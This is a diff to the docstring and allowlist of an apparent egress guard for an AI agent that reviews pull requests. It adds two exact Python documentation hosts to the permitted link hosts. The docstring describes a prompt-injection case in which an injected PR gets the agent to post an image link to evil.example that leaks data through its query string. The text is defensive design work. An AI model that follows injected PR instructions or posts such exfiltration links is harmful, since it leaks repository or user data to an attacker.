@@ -14,8 +14,10 @@ Two separate allowlists, because they protect against different things:
   injected PR can ask the agent to post ``![x](https://evil.example/?d=...)``;
   GitHub then fetches that URL, leaking whatever was put in the query string.
   ``extract_link_hosts`` finds those hosts so the Guard can block the post.
-  Posted links only ever need to point at GitHub, so this list is GitHub
-  hosts only. The CI-log hosts (``*.actions.githubusercontent.com``,
+  Posted links only need GitHub plus the read-only Python docs (lint
+  comments cite PEP 8 and the stdlib docs): ``docs.python.org`` and
+  ``peps.python.org`` are listed exactly, never ``*.python.org``, because
+  other subdomains (the wiki, for one) host user-editable content. The CI-log hosts (``*.actions.githubusercontent.com``,
   ``*.blob.core.windows.net``) are deliberately egress-only: anyone can
   create a blob storage account and read its access logs, so allowing it in
   posted links would reopen the image-URL exfiltration path.
@@ -53,10 +55,13 @@ DEFAULT_EGRESS_HOSTS: tuple[str, ...] = (
     "::1",
 )
 
-# Hosts posted text may link to: GitHub only (see module docstring).
+# Hosts posted text may link to: GitHub plus two read-only Python doc hosts
+# (see module docstring). The python.org hosts are exact, not wildcards.
 DEFAULT_LINK_HOSTS: tuple[str, ...] = (
     "github.com",
     "*.github.com",                       # includes api., codeload. and gist.
+    "docs.python.org",
+    "peps.python.org",
 )
 
 _MAX_HOST_IN_REASON = 80
